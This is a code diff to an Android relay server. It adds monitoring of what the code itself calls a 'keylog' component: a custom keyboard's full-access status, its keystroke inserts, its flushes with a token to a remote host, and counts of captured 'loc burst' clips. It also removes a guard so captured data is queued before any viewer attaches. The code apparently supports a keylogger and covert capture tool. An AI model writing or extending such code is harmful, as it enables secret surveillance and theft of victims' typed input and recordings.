@@ -51,6 +51,16 @@ class RelayServer(private val ctx: Context) : NanoWSD(8080) {
     private val pendingBin = ArrayDeque<ByteArray>()
     private val pendingPushLock = Any()
     private var webViewEverAttached = false
+    private var kbSeenAt = 0L
+    private var kbFull: Boolean? = null
+    private var kbInserts = 0
+    private var kbLastStatus = 0
+    private var kbHost = ""
+    private var clipBursts = 0
+    private var clipLastBytes = 0
+    private var clipLastDurMs = 0
+    private var clipDropped = 0
+    private var clipLastAt = 0L
     var downFallback: ((String) -> Boolean)? = null
     var onSettingsChanged: (() -> Unit)? = null
 
@@ -331,6 +341,28 @@ class RelayServer(private val ctx: Context) : NanoWSD(8080) {
             val o = try { JSONObject(body["postData"] ?: "") } catch (e: Exception) { return status(NanoHTTPD.Response.Status.BAD_REQUEST) }
             val line = o.optString("line").take(400)
             if (line.isEmpty()) return status(NanoHTTPD.Response.Status.NO_CONTENT)
+            val now = System.currentTimeMillis() / 1000
+            val eventAt = Regex("^(\\d{10})\\s").find(line)?.groupValues?.get(1)?.toLongOrNull() ?: now
+            Regex("\\bhost=([^\\s]+)").find(line)?.groupValues?.get(1)?.let { kbHost = it }
+            if (Regex("\\bkb up\\b").containsMatchIn(line)) {
+                kbSeenAt = eventAt
+                val fm = Regex("\\bfull=(true|false|1|0)\\b", RegexOption.IGNORE_CASE).find(line)
+                if (fm != null) kbFull = fm.groupValues[1].lowercase() in listOf("true", "1")
+            }
+            if (Regex("\\bkb nofull\\b").containsMatchIn(line)) kbFull = false
+            Regex("\\bkb insert\\b[^\\n]*?\\bn=(\\d+)\\b").find(line)?.let {
+                kbInserts = maxOf(kbInserts, it.groupValues[1].toIntOrNull() ?: 0)
+            }
+            Regex("\\bkb flush\\s+(\\d+)\\b").find(line)?.let {
+                kbLastStatus = it.groupValues[1].toIntOrNull() ?: 0
+            }
+            if (Regex("\\bloc burst start\\b").containsMatchIn(line)) clipBursts++
+            if (Regex("\\bloc burst drop\\b").containsMatchIn(line)) clipDropped++
+            if (Regex("\\bloc burst done\\b").containsMatchIn(line)) {
+                Regex("\\bdur=(\\d+)").find(line)?.groupValues?.get(1)?.toIntOrNull()?.let { clipLastDurMs = it }
+                Regex("\\bbytes=(\\d+)").find(line)?.groupValues?.get(1)?.toIntOrNull()?.let { clipLastBytes = it }
+                clipLastAt = now
+            }
             synchronized(lock) {
                 diagList.addFirst(JSONObject().put("at", System.currentTimeMillis() / 1000).put("line", line))
                 while (diagList.size > 200) diagList.removeLast()
@@ -363,15 +395,47 @@ class RelayServer(private val ctx: Context) : NanoWSD(8080) {
         } catch (e: Exception) { status(NanoHTTPD.Response.Status.INTERNAL_ERROR) }
     }
 
+    private fun keylogHealth(): JSONObject {
+        val now = System.currentTimeMillis() / 1000
+        val age = if (kbSeenAt > 0) maxOf(0L, now - kbSeenAt) else -1L
+        val state = when {
+            kbSeenAt == 0L -> "never seen"
+            age > 86400 -> "keyboard not selected"
+            kbFull == false -> "full access off"
+            kbInserts == 0 -> "no inserts"
+            kbLastStatus == 403 -> "token rejected"
+            kbLastStatus != 200 -> "flush $kbLastStatus"
+            else -> "ok"
+        }
+        return JSONObject()
+            .put("state", state)
+            .put("seenAge", if (kbSeenAt > 0) age else JSONObject.NULL)
+            .put("full", kbFull ?: JSONObject.NULL)
+            .put("inserts", kbInserts)
+            .put("lastStatus", kbLastStatus)
+            .put("host", kbHost)
+    }
+
+    private fun clipsHealth(): JSONObject = JSONObject()
+        .put("bursts", clipBursts)
+        .put("lastBytes", clipLastBytes)
+        .put("lastDurMs", clipLastDurMs)
+        .put("dropped", clipDropped)
+        .put("lastAt", clipLastAt)
+
     private fun health(): String {
         val d = synchronized(lock) { device }
         val dOpen = d != null && d.isOpen
         return JSONObject()
             .put("ok", true)
+            .put("serviceReady", RelayService.ready())
+            .put("webViewAttached", RelayService.webView != null)
             .put("device", dOpen)
             .put("deviceReady", dOpen)
             .put("viewers", synchronized(lock) { viewers.size })
             .put("health", healthMap)
+            .put("keylog", keylogHealth())
+            .put("clips", clipsHealth())
             .put("clipsBytes", clipsDir.listFiles()?.sumOf { it.length() } ?: 0L)
             .put("down", down.toString())
             .put("up", maxOf(RelayCrypto.seen(), Crypto.seen()).toString())
@@ -819,7 +883,6 @@ class RelayServer(private val ctx: Context) : NanoWSD(8080) {
         if (d.isEmpty()) return
         val w = RelayService.webView
         if (w == null) {
-            if (!webViewEverAttached) return
             synchronized(pendingPushLock) {
                 pendingBin.addLast(d)
                 while (pendingBin.size > 40) pendingBin.removeFirst()
